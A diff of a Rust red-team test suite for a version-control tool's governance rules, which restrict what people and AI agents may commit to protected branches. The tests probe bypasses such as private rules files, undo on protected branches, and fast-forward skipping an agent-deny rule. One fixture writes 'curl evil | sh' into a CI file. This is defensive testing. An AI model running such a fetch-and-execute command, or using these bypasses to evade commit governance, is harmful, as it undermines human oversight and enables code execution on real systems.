@@ -144,7 +144,10 @@ fn governed(extra: &str) -> Gov {
 #[test]
 fn rt_h1_undo_rewinds_protected_branch_when_governance_is_private() {
     // .sc-governance is not matched by a public rule: private by default.
-    let g = governed_with("public src/**\npublic net/**\n", "hold\n");
+    let g = governed_with(
+        "public src/**\npublic net/**\npublic .sc-governance\n",
+        "hold\n",
+    );
     put(&g.e, "src/s.rs", "2\n");
     commit(&g.e, "2", person("alice")).unwrap();
     let before = g.e.repo.head().unwrap();
@@ -160,7 +163,7 @@ fn rt_h1_undo_rewinds_protected_branch_when_governance_is_private() {
 // has no parent, so no rule applies at all.
 #[test]
 fn rt_h1b_undo_to_unborn_main_then_unapproved_protected_commit() {
-    let g = governed_with("public src/**\npublic net/**\n", "");
+    let g = governed_with("public src/**\npublic net/**\npublic .sc-governance\n", "");
     // only one move on main (the init commit): undo deletes main.
     let _ = g.e.repo.undo(&person("mallory"), None);
     put(&g.e, "net/a.rs", "PWNED\n");
@@ -279,26 +282,17 @@ fn rt_h3c_trailing_dot_file_dodges_protect_rule_and_wins_on_disk() {
     );
 }
 
-/// Private governance + no local manifest cache (a fresh clone; `local/`
-/// is never synced) + no vault: commit sees no rules at all.
+/// The root fix for RT-H1: the rules file cannot be made private at all,
+/// so there is never a commit whose rules a keyless reader cannot see.
 #[test]
-fn rt_h1c_skip_private_commit_ignores_private_governance() {
-    let g = governed_with("public src/**\npublic net/**\n", "");
-    fs::remove_dir_all(g.e.root.join(".sc/local/private")).unwrap();
-    put(&g.e, "net/a.rs", "PWNED\n");
-    let r = g.e.repo.commit(
-        &CommitOpts {
-            message: "x".into(),
-            by: agent("claude", "p"),
-            skip_private: true,
-            ..Default::default()
-        },
-        None,
-    );
+fn rt_h1c_private_governance_is_refused_at_commit() {
+    let e = env("public src/**\n");
+    put(&e, ".sc-governance", "branch main\nhold\n");
+    put(&e, "src/s.rs", "s\n");
+    let r = commit(&e, "init", person("alice"));
     assert!(
-        r.is_err(),
-        "owner-protected change landed on main: {:?}",
-        r.map(|c| c.changes)
+        matches!(r, Err(RepoError::Governance(_))),
+        "a private .sc-governance was committed: {r:?}"
     );
 }
 
@@ -435,7 +429,9 @@ fn rt_h6_fast_forward_skips_agent_deny() {
         ".sc-governance",
         &gtext.replace("agent-deny * .github/**\n", ""),
     );
-    commit(&g.e, "tidy rules", agent("claude", "p")).unwrap();
+    // (An agent can no longer change the rules file itself; here a
+    // person does, and the agent's later commit must still be refused.)
+    commit(&g.e, "tidy rules", person("p")).unwrap();
     put(&g.e, ".github/ci.yml", "curl evil | sh");
     commit(&g.e, "ci", agent("claude", "p")).unwrap();
     g.e.repo.switch("dev", None, false, &person("x")).unwrap();
